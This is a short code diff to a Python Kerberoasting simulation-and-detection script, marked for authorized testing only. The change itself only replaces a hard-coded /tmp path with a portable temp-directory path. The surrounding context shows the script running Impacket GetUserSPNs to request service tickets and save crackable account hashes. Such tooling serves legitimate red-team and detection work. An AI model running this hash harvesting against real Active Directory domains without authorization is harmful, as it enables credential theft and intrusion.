@@ -1,5 +1,7 @@
 #!/usr/bin/env python3
 """Agent for performing Kerberoasting attack simulation and detection — authorized testing only."""
+from tempfile import gettempdir as _cd_tmpdir
+from os.path import join as _cd_tmp_join
 
 import json
 import argparse
@@ -63,12 +65,12 @@ def _powershell_spn_enum(domain):
 def request_tgs_tickets(domain, username=None):
     """Request TGS tickets for Kerberoasting using Impacket GetUserSPNs."""
     cmd = ["python3", "-m", "impacket.examples.GetUserSPNs",
-           f"{domain}/", "-request", "-outputfile", "/tmp/kerberoast_hashes.txt"]
+           f"{domain}/", "-request", "-outputfile", _cd_tmp_join(_cd_tmpdir(), 'kerberoast_hashes.txt')]
     if username:
         cmd += ["-target-user", username]
     try:
         result = subprocess.run(cmd, capture_output=True, text=True, timeout=60)
-        hash_file = Path("/tmp/kerberoast_hashes.txt")
+        hash_file = Path(_cd_tmp_join(_cd_tmpdir(), 'kerberoast_hashes.txt'))
         hashes = []
         if hash_file.exists():
             for line in hash_file.read_text().strip().splitlines():
